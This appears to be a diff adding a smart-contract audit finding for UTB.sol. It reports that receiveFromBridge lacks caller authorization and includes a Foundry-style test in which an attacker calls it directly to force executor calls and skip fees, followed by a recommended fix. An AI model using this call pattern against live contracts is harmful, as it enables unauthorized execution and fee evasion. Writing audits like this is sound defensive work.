@@ -1,0 +1,60 @@
+I found **1 access control issue** in `UTB.sol`.
+
+---
+
+### 1) `receiveFromBridge` — missing caller authorization  
+**Function:** `receiveFromBridge(...)`  
+**Location:** `UTB.sol` (near end of contract, around lines **440-455**)
+
+**Why this is an access control issue:**
+- `receiveFromBridge` is intended to be the destination-chain entrypoint for bridge delivery, but it is declared `public` with **no restriction** (e.g., no `onlyOwner`, no `onlyBridgeAdapter`, no allowlist check).
+- Any external account can invoke it and force UTB to run `_swapAndExecute(...)`, which can trigger downstream `executor.execute(...)` calls.
+- This enables unauthorized users to use a privileged bridge-only flow (including bypassing fee collection logic present in `swapAndExecute`), and to trigger arbitrary target/payload execution through the configured executor path.
+
+---
+
+## Proof of Concept (minimal)
+
+```solidity
+// Attacker can call receiveFromBridge directly (no bridge adapter auth check).
+
+// Preconditions by owner (normal setup):
+// - setExecutor(mockExecutor)
+// - setWrapped(mockWETH)
+// - registerSwapper(mockSwapperWithId1)
+
+function test_Unauthorized_receiveFromBridge() public {
+    // attacker crafts a post-bridge swap payload with amountIn = 0
+    SwapParams memory p = SwapParams({
+        amountIn: 0,
+        amountOut: 0,
+        tokenIn: address(mockERC20),   // standard ERC20
+        tokenOut: address(mockERC20),
+        direction: 0,
+        path: ""
+    });
+
+    SwapInstructions memory post = SwapInstructions({
+        swapperId: 1,
+        swapPayload: abi.encode(p)
+    });
+
+    // attacker calls bridge-receive entrypoint directly
+    vm.prank(attacker);
+    utb.receiveFromBridge(
+        post,
+        address(target),         // arbitrary target
+        address(0),              // paymentOperator
+        abi.encodeWithSignature("doSomething()"),
+        payable(attacker)
+    );
+
+    // ✅ succeeds (no auth check), and mockExecutor gets invoked.
+}
+```
+
+**Expected secure behavior:**  
+`receiveFromBridge` should restrict `msg.sender` to trusted bridge adapter(s), e.g.:
+- `require(isRegisteredBridgeAdapter[msg.sender], "unauthorized bridge caller");`
+or equivalent mapping-based adapter-auth enforcement.
+
